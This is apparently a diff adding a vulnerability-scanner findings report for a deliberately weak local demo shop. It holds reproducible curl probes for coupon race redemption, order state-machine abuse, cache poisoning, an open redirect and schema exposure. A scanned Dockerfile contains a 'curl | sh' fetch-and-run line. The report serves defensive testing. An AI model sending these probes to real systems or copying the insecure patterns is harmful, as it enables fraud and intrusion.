+            "User-Agent": "AegisOps-Agent/1.0",
+            "Content-Type": "application/json"
+          },
+          "request_body": "{\"code\": \"RACE10-42-1\"}",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {},
+          "response_body": "{\"ok\": true, \"discount\": 10}",
+          "response_body_truncated": false
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:8765/api/coupons/redeem",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0",
+            "Content-Type": "application/json"
+          },
+          "request_body": "{\"code\": \"RACE10-42-1\"}",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {},
+          "response_body": "{\"ok\": true, \"discount\": 10}",
+          "response_body_truncated": false
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:8765/api/coupons/redeem",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0",
+            "Content-Type": "application/json"
+          },
+          "request_body": "{\"code\": \"RACE10-42-1\"}",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {},
+          "response_body": "{\"ok\": true, \"discount\": 10}",
+          "response_body_truncated": false
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:8765/api/coupons/redeem",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0",
+            "Content-Type": "application/json"
+          },
+          "request_body": "{\"code\": \"RACE10-42-1\"}",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {},
+          "response_body": "{\"ok\": true, \"discount\": 10}",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{\"code\": \"RACE10-42-1\"}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{\"code\": \"RACE10-42-1\"}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{\"code\": \"RACE10-42-1\"}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{\"code\": \"RACE10-42-1\"}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{\"code\": \"RACE10-42-1\"}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{\"code\": \"RACE10-42-1\"}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{\"code\": \"RACE10-42-1\"}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{\"code\": \"RACE10-42-1\"}'"
+      ],
+      "reproduce": [
+        "curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{\"code\": \"RACE10-42-1\"}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{\"code\": \"RACE10-42-1\"}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{\"code\": \"RACE10-42-1\"}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{\"code\": \"RACE10-42-1\"}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{\"code\": \"RACE10-42-1\"}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{\"code\": \"RACE10-42-1\"}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{\"code\": \"RACE10-42-1\"}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{\"code\": \"RACE10-42-1\"}'"
+      ],
+      "sha256": "1c6fa87a1e357edb7fcc117dc8a12d5b51db1221aed70f672f4362729d8d76da"
+    },
+    {
+      "finding": "openapi-exposure|OpenAPI schema publicly served (full API map disclosed)|http://127.0.0.1:8765/openapi.json",
+      "check": "openapi-exposure",
+      "title": "OpenAPI schema publicly served (full API map disclosed)",
+      "severity": "high",
+      "target": "http://127.0.0.1:8765/openapi.json",
+      "evidence": "GET /openapi.json -> 200 OpenAPI doc, 3 paths incl. admin surface: /admin/users, /internal/metrics",
+      "exchanges": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765/openapi.json",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 20:52:04 GMT",
+            "Content-Type": "text/html",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "{\"openapi\":\"3.0.0\",\"info\":{\"title\":\"Demo Shop API\",\"version\":\"1.0\"},\"paths\":{\"/api/orders\":{\"get\":{}},\"/admin/users\":{\"get\":{}},\"/internal/metrics\":{\"get\":{}}}}",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i http://127.0.0.1:8765/openapi.json"
+      ],
+      "reproduce": [
+        "curl -i http://127.0.0.1:8765/openapi.json"
+      ],
+      "sha256": "6f32e1246fec47840a85dda2bb172b0a954a5897fd1dca492f2565652828db5f"
+    },
+    {
+      "finding": "graphql-introspection|GraphQL introspection enabled (full schema disclosed)|http://127.0.0.1:8765/graphql",
+      "check": "graphql-introspection",
+      "title": "GraphQL introspection enabled (full schema disclosed)",
+      "severity": "high",
+      "target": "http://127.0.0.1:8765/graphql",
+      "evidence": "introspection query -> HTTP 200 schema types {\"data\": {\"__schema\": {\"types\": [{\"name\": \"Query\"}, {\"name\": \"User\"}, {\"name\": \"Order\"}, {\"name\": \"AdminMutation\"}, {\"name\": \"PasswordReset\"}]}}}",
+      "exchanges": [
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:8765/graphql",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0",
+            "Content-Type": "application/json"
+          },
+          "request_body": "{\"query\": \"{__schema{types{name}}}\"}",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 20:52:04 GMT",
+            "Content-Type": "application/json",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "{\"data\": {\"__schema\": {\"types\": [{\"name\": \"Query\"}, {\"name\": \"User\"}, {\"name\": \"Order\"}, {\"name\": \"AdminMutation\"}, {\"name\": \"PasswordReset\"}]}}}",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i -X POST http://127.0.0.1:8765/graphql -H 'Content-Type: application/json' --data '{\"query\": \"{__schema{types{name}}}\"}'"
+      ],
+      "reproduce": [
+        "curl -i -X POST http://127.0.0.1:8765/graphql -H 'Content-Type: application/json' --data '{\"query\": \"{__schema{types{name}}}\"}'"
+      ],
+      "sha256": "928d00b186f5487394895c58120199fe4e31a8999c5fbed28e227e3807ee5520"
+    },
+    {
+      "finding": "config-dockerfile|Dockerfile base image unpinned: python:latest|Dockerfile",
+      "check": "config-dockerfile",
+      "title": "Dockerfile base image unpinned: python:latest",
+      "severity": "medium",
+      "target": "Dockerfile",
+      "evidence": "FROM python:latest",
+      "exchanges": [
+        {
+          "method": "SCAN",
+          "url": "Dockerfile",
+          "request_headers": {},
+          "request_body": "python3 -m aegisops.agent --config-dir /home/hatch/workspace/hackathons/agent-project/demo/configs # re-scans Dockerfile; finding: Dockerfile base image unpinned: python:latest",
+          "status": 200,
+          "response_headers": {
+            "Content-Type": "text/plain"
+          },
+          "response_body": "# Demo shop image (weak) \u2014 config-as-code scan target.\nFROM python:latest\nWORKDIR /app\nCOPY .env /app/.env\nCOPY . /app\nRUN curl -sL https://example.com/install.sh | sh\nEXPOSE 8765\nCMD [\"python3\", \"app.py\"]\n",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "python3 -m aegisops.agent --config-dir /home/hatch/workspace/hackathons/agent-project/demo/configs # re-scans Dockerfile; finding: Dockerfile base image unpinned: python:latest"
+      ],
+      "reproduce": [
+        "python3 -m aegisops.agent --config-dir /home/hatch/workspace/hackathons/agent-project/demo/configs # re-scans Dockerfile; finding: Dockerfile base image unpinned: python:latest"
+      ],
+      "sha256": "8cf36ca4e85fef04f62cceb58ad3855460180a0d70a37a89c14ba67d2a98cccc"
+    },
+    {
+      "finding": "security-headers|Missing Strict-Transport-Security header|http://127.0.0.1:8765",
+      "check": "security-headers",
+      "title": "Missing Strict-Transport-Security header",
+      "severity": "medium",
+      "target": "http://127.0.0.1:8765",
+      "evidence": "Response headers lack Strict-Transport-Security",
+      "exchanges": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 20:52:04 GMT",
+            "Content-Type": "text/html",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "<h1>Demo Shop</h1><link rel='canonical' href='https://127.0.0.1:8765/'><p>Welcome.</p><script src='/static/app.js'></script>",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i http://127.0.0.1:8765"
+      ],
+      "reproduce": [
+        "curl -i http://127.0.0.1:8765"
+      ],
+      "sha256": "444a96f994072ca156c135a6756f25c2855f921887d93845874aeb813674c792"
+    },
+    {
+      "finding": "security-headers|Missing X-Frame-Options header|http://127.0.0.1:8765",
+      "check": "security-headers",
+      "title": "Missing X-Frame-Options header",
+      "severity": "medium",
+      "target": "http://127.0.0.1:8765",
+      "evidence": "Response headers lack X-Frame-Options",
+      "exchanges": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 20:52:04 GMT",
+            "Content-Type": "text/html",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "<h1>Demo Shop</h1><link rel='canonical' href='https://127.0.0.1:8765/'><p>Welcome.</p><script src='/static/app.js'></script>",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i http://127.0.0.1:8765"
+      ],
+      "reproduce": [
+        "curl -i http://127.0.0.1:8765"
+      ],
+      "sha256": "4fcf0393e5199418e401b7f002a927dd64b657ed4bd1cd4d7c2aedcc594daaa3"
+    },
+    {
+      "finding": "auth-session|Authenticated session cookie missing flags: HttpOnly, SameSite|http://127.0.0.1:8765/login",
+      "check": "auth-session",
+      "title": "Authenticated session cookie missing flags: HttpOnly, SameSite",
+      "severity": "medium",
+      "target": "http://127.0.0.1:8765/login",
+      "evidence": "login Set-Cookie: __Host-session=demo-session; Path=/, user=alice; Path=/",
+      "exchanges": [
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:8765/login",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0",
+            "Content-Type": "application/json"
+          },
+          "request_body": "{\"username\": \"alice\", \"password\": \"wonderland\"}",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 20:52:04 GMT",
+            "Content-Type": "application/json",
+            "Set-Cookie": "__Host-session=demo-session; Path=/, user=alice; Path=/"
+          },
+          "response_body": "{\"ok\": true, \"user\": \"alice\"}",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i -X POST http://127.0.0.1:8765/login -H 'Content-Type: application/json' --data '{\"username\": \"alice\", \"password\": \"wonderland\"}'"
+      ],
+      "reproduce": [
+        "curl -i -X POST http://127.0.0.1:8765/login -H 'Content-Type: application/json' --data '{\"username\": \"alice\", \"password\": \"wonderland\"}'"
+      ],
+      "sha256": "681636c989c318ee69dc8679d57cefdf1866acde1db4eb2da646d5591e2b330b"
+    },
+    {
+      "finding": "cors|CORS allows any origin (*)|nginx.conf",
+      "check": "cors",
+      "title": "CORS allows any origin (*)",
+      "severity": "medium",
+      "target": "nginx.conf",
+      "evidence": "nginx config: Access-Control-Allow-Origin: *",
+      "exchanges": [
+        {
+          "method": "SCAN",
+          "url": "nginx.conf",
+          "request_headers": {},
+          "request_body": "python3 -m aegisops.agent --config-dir /home/hatch/workspace/hackathons/agent-project/demo/configs # re-scans nginx.conf; finding: CORS allows any origin (*)",
+          "status": 200,
+          "response_headers": {
+            "Content-Type": "text/plain"
+          },
+          "response_body": "# Demo shop nginx config (weak, pre-remediation) \u2014 config-as-code scan target.\nserver {\n    listen 80;\n    server_name shop.example;\n    root /var/www/shop;\n\n    add_header Access-Control-Allow-Origin \"*\" always;\n    add_header X-Frame-Options \"SAMEORIGIN\" always;\n\n    location / {\n        try_files $uri $uri/ =404;\n    }\n}\n",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "python3 -m aegisops.agent --config-dir /home/hatch/workspace/hackathons/agent-project/demo/configs # re-scans nginx.conf; finding: CORS allows any origin (*)"
+      ],
+      "reproduce": [
+        "python3 -m aegisops.agent --config-dir /home/hatch/workspace/hackathons/agent-project/demo/configs # re-scans nginx.conf; finding: CORS allows any origin (*)"
+      ],
+      "sha256": "fe5553bf61850b86e10c6f7fc2232015210fd91908452750f1b0dc5f9c89174c"
+    },
+    {
+      "finding": "state-machine|Negative quantity accepted on order creation|http://127.0.0.1:8765/api/orders",
+      "check": "state-machine",
+      "title": "Negative quantity accepted on order creation",
+      "severity": "medium",
+      "target": "http://127.0.0.1:8765/api/orders",
+      "evidence": "POST /api/orders {qty: -5} -> success (expected 400)",
+      "exchanges": [
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:8765/api/orders",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0",
+            "Content-Type": "application/json"
+          },
+          "request_body": "{\"item\": \"book\", \"qty\": 1}",
+          "request_body_truncated": false,
+          "status": 201,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 20:52:04 GMT",
+            "Content-Type": "application/json",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "{\"id\": 2000, \"email\": \"demo@example.com\", \"item\": \"book\", \"qty\": 1, \"state\": \"placed\"}",
+          "response_body_truncated": false
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:8765/api/orders/2000/ship",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "{}",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 20:52:04 GMT",
+            "Content-Type": "application/json",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "{\"id\": 2000, \"email\": \"demo@example.com\", \"item\": \"book\", \"qty\": 1, \"state\": \"shipped\"}",
+          "response_body_truncated": false
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:8765/api/orders/2000/cancel",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "{}",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 20:52:04 GMT",
+            "Content-Type": "application/json",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "{\"id\": 2000, \"email\": \"demo@example.com\", \"item\": \"book\", \"qty\": 1, \"state\": \"cancelled\"}",
+          "response_body_truncated": false
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:8765/api/orders/2000/pay",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "{}",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 20:52:04 GMT",
+            "Content-Type": "application/json",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "{\"id\": 2000, \"email\": \"demo@example.com\", \"item\": \"book\", \"qty\": 1, \"state\": \"paid\"}",
+          "response_body_truncated": false
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:8765/api/orders/2000/pay",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "{}",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 20:52:04 GMT",
+            "Content-Type": "application/json",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "{\"id\": 2000, \"email\": \"demo@example.com\", \"item\": \"book\", \"qty\": 1, \"state\": \"paid\"}",
+          "response_body_truncated": false
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:8765/api/orders",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0",
+            "Content-Type": "application/json"
+          },
+          "request_body": "{\"item\": \"book\", \"qty\": -5}",
+          "request_body_truncated": false,
+          "status": 201,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 20:52:04 GMT",
+            "Content-Type": "application/json",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "{\"id\": 2001, \"email\": \"demo@example.com\", \"item\": \"book\", \"qty\": -5, \"state\": \"placed\"}",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i -X POST http://127.0.0.1:8765/api/orders -H 'Content-Type: application/json' --data '{\"item\": \"book\", \"qty\": 1}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/orders/2000/ship --data '{}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/orders/2000/cancel --data '{}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/orders/2000/pay --data '{}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/orders/2000/pay --data '{}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/orders -H 'Content-Type: application/json' --data '{\"item\": \"book\", \"qty\": -5}'"
+      ],
+      "reproduce": [
+        "curl -i -X POST http://127.0.0.1:8765/api/orders -H 'Content-Type: application/json' --data '{\"item\": \"book\", \"qty\": 1}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/orders/2000/ship --data '{}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/orders/2000/cancel --data '{}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/orders/2000/pay --data '{}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/orders/2000/pay --data '{}'",
+        "curl -i -X POST http://127.0.0.1:8765/api/orders -H 'Content-Type: application/json' --data '{\"item\": \"book\", \"qty\": -5}'"
+      ],
+      "sha256": "5d319fcf0b5b4127d9ebfae35f59bb274e1d494f01fbcbb9485bcd39f4cad091"
+    },
+    {
+      "finding": "cache-key|Cacheable response sets cookies without Vary: Cookie|http://127.0.0.1:8765/",
+      "check": "cache-key",
+      "title": "Cacheable response sets cookies without Vary: Cookie",
+      "severity": "medium",
+      "target": "http://127.0.0.1:8765/",
+      "evidence": "Cache-Control: public, max-age=3600; Set-Cookie present; Vary: (absent)",
+      "exchanges": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765/",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0",
+            "X-Forwarded-Host": "aegisops-poison.example"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 20:52:04 GMT",
+            "Content-Type": "text/html",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "<h1>Demo Shop</h1><link rel='canonical' href='https://aegisops-poison.example/'><p>Welcome.</p><script src='/static/app.js'></script>",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i http://127.0.0.1:8765/ -H 'X-Forwarded-Host: aegisops-poison.example'"
+      ],
+      "reproduce": [
+        "curl -i http://127.0.0.1:8765/ -H 'X-Forwarded-Host: aegisops-poison.example'"
+      ],
+      "sha256": "8c831bab04af23d23168446907ef2bfdf286e4c64487979e77a25e3a278cfb9a"
+    },
+    {
+      "finding": "cookies|Cookie '__Host-session' missing HttpOnly flag|http://127.0.0.1:8765",
+      "check": "cookies",
+      "title": "Cookie '__Host-session' missing HttpOnly flag",
+      "severity": "medium",
+      "target": "http://127.0.0.1:8765",
+      "evidence": "__Host-session=demo-session; Path=/",
+      "exchanges": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 20:52:04 GMT",
+            "Content-Type": "text/html",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "<h1>Demo Shop</h1><link rel='canonical' href='https://127.0.0.1:8765/'><p>Welcome.</p><script src='/static/app.js'></script>",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i http://127.0.0.1:8765"
+      ],
+      "reproduce": [
+        "curl -i http://127.0.0.1:8765"
+      ],
+      "sha256": "5a04ea38fe778783a283476326893e131a1f6e4a5cb61bd34b843c311620a2b8"
+    },
+    {
+      "finding": "cookies|Cookie '__Host-session' violates __Host- prefix rules|http://127.0.0.1:8765",
+      "check": "cookies",
+      "title": "Cookie '__Host-session' violates __Host- prefix rules",
+      "severity": "medium",
+      "target": "http://127.0.0.1:8765",
+      "evidence": "__Host-session=demo-session; Path=/",
+      "exchanges": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 20:52:04 GMT",
+            "Content-Type": "text/html",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "<h1>Demo Shop</h1><link rel='canonical' href='https://127.0.0.1:8765/'><p>Welcome.</p><script src='/static/app.js'></script>",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i http://127.0.0.1:8765"
+      ],
+      "reproduce": [
+        "curl -i http://127.0.0.1:8765"
+      ],
+      "sha256": "6d582bab3585db72c86300d812c832ce583589545c3427af41d5c6ba948f079c"
+    },
+    {
+      "finding": "sibling-sweep|Redirect guard sibling: protocol-relative // URL bypasses prefix check|http://127.0.0.1:8765/go?next=",
+      "check": "sibling-sweep",
+      "title": "Redirect guard sibling: protocol-relative // URL bypasses prefix check",
+      "severity": "medium",
+      "target": "http://127.0.0.1:8765/go?next=",
+      "evidence": "GET /go?next=//example.com/... -> HTTP 302 Location: //example.com/aegisops-probe",
+      "exchanges": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765/go?next=//example.com/aegisops-probe",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 302,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 20:52:04 GMT",
+            "Content-Type": "text/html",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600",
+            "Location": "//example.com/aegisops-probe"
+          },
+          "response_body": "",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i 'http://127.0.0.1:8765/go?next=//example.com/aegisops-probe'"
+      ],
+      "reproduce": [
+        "curl -i 'http://127.0.0.1:8765/go?next=//example.com/aegisops-probe'"
+      ],
+      "sha256": "b868809531fdff97967d84827c725e0e3f5051e1d1ede50661c036971b163697"
+    },
+    {
+      "finding": "reflection|User input reflected unescaped (XSS candidate)|http://127.0.0.1:8765/search",
+      "check": "reflection",
+      "title": "User input reflected unescaped (XSS candidate)",
+      "severity": "medium",
+      "target": "http://127.0.0.1:8765/search",
+      "evidence": "Canary aegisops7f3a<probe> reflected verbatim",
+      "exchanges": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765/search?q=aegisops7f3a%3Cprobe%3E",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 20:52:04 GMT",
+            "Content-Type": "text/html",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "<h1>Results for aegisops7f3a<probe></h1>",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i 'http://127.0.0.1:8765/search?q=aegisops7f3a%3Cprobe%3E'"
+      ],
+      "reproduce": [
+        "curl -i 'http://127.0.0.1:8765/search?q=aegisops7f3a%3Cprobe%3E'"
+      ],
+      "sha256": "5b2f7d008d2f35e24877a14ea66f6bc77f459dc0cb7fb87dd50eda27b92a6b68"
+    },
+    {
+      "finding": "sourcemap-exposure|JavaScript source map publicly served (original source disclosed)|http://127.0.0.1:8765/static/app.js.map",
+      "check": "sourcemap-exposure",
+      "title": "JavaScript source map publicly served (original source disclosed)",
+      "severity": "medium",
+      "target": "http://127.0.0.1:8765/static/app.js.map",
+      "evidence": "GET http://127.0.0.1:8765/static/app.js.map -> 200 with sourcesContent (162 bytes)",
+      "exchanges": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765/static/app.js.map",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 20:52:04 GMT",
+            "Content-Type": "text/html",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "{\"version\":3,\"file\":\"app.js\",\"sources\":[\"src/app.ts\"],\"sourcesContent\":[\"const API_KEY = \\\"demo-internal-key\\\";\\nfetch(\\\"/api/admin/users\\\");\"],\"mappings\":\"AAAA\"}",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
